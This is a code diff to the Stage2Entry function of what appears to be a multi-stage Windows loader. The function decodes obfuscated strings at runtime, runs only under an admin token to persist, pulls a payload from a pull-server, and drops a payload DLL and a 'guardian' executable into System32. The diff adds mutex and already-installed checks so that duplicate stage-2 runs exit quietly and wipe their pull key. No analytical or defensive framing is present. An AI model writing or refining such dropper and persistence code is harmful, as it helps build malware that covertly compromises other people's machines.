@@ -187,6 +187,39 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return;
     if (!IsAdmin()) return;  // never persist from a non-admin token
 
+    // The elevation hand-off can deliver stage 2 more than once (seen as two
+    // full pull sequences seconds apart in the pull-server log). One install
+    // at a time: the duplicate exits on the shared mutex.
+    WCHAR mutexPrefix[128] = {0};
+    StreamDecodeWide(kGuardGlobalPrefix, sizeof(kGuardGlobalPrefix), mutexPrefix, 128);
+    if (mutexPrefix[0]) {
+        WCHAR mutexName[192] = {0};
+        if (swprintf_s(mutexName, 192, L"%s%s-s2", mutexPrefix, g_cfg.volumeSerial) > 0) {
+            HANDLE once = CreateMutexW(NULL, TRUE, mutexName);
+            if (once && GetLastError() == ERROR_ALREADY_EXISTS) {
+                SafeCloseHandle(once);
+                SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+                return;
+            }
+            // Held for the process lifetime; the kernel releases it on exit.
+        }
+    }
+
+    // Idempotent install: one launch can deliver stage 2 several times in a
+    // row (three stage-1 entries observed in a single trace). The mutex above
+    // only serializes concurrent runs - once the artifacts are on disk, a
+    // follow-up instance has nothing to add and exits here.
+    {
+        WCHAR installedName[64] = {0};
+        StreamDecodeWide(kGuardianName, sizeof(kGuardianName), installedName, 64);
+        WCHAR installedPath[MAX_PATH_LEN] = {0};
+        if (installedName[0] &&
+            BuildSystem32Path(installedName, installedPath, MAX_PATH_LEN) &&
+            GetFileAttributesW(installedPath) != INVALID_FILE_ATTRIBUTES) {
+            SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+            return;
+        }
+    }
     // stage 2: pull + write + install. The payload DLL goes first so a
     // partial install never leaves an activation binary without its module —
     // the guardian exe is the artifact that implies activation.
